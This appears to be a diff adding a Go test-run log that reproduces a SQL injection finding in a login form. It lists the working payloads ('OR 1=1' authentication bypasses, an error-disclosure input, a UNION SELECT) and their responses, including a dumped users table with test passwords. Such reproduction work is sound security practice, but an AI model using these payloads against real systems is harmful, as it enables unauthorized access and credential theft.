@@ -1,0 +1,23 @@
+$ go -C ./work/repro-2 test -v -count=1 ./findings/fnd_b72f64c8/
+=== RUN   TestLoginSQLInjection
+=== RUN   TestLoginSQLInjection/1_baseline_wrong_password
+=== RUN   TestLoginSQLInjection/2_auth_bypass_username
+=== RUN   TestLoginSQLInjection/3_auth_bypass_password
+=== RUN   TestLoginSQLInjection/4_error_based_disclosure
+=== RUN   TestLoginSQLInjection/5_union_extract_users_table
+--- PASS: TestLoginSQLInjection (0.01s)
+    --- PASS: TestLoginSQLInjection/1_baseline_wrong_password (0.00s)
+    --- PASS: TestLoginSQLInjection/2_auth_bypass_username (0.00s)
+    --- PASS: TestLoginSQLInjection/3_auth_bypass_password (0.00s)
+    --- PASS: TestLoginSQLInjection/4_error_based_disclosure (0.00s)
+    --- PASS: TestLoginSQLInjection/5_union_extract_users_table (0.00s)
+PASS
+ok  	exocomp-repro-2/findings/fnd_b72f64c8	0.008s
+exit code: 0
+
+Assertions verified against live responses (see fnd_b72f64c8_login_sqli_responses.txt):
+  1) admin/wrongpassword   -> 200 "Invalid credentials."
+  2) "' OR '1'='1' --"/x  -> 200 "Welcome, admin (admin)."
+  3) alice/"' OR '1'='1"  -> 200 "Welcome, admin (admin)."
+  4) "admin'"/x           -> 500 "SQL error: unrecognized token: \"x'\""
+  5) UNION SELECT users    -> 200 "Welcome, admin:admin:admin,alice:wonderland:user (x)."
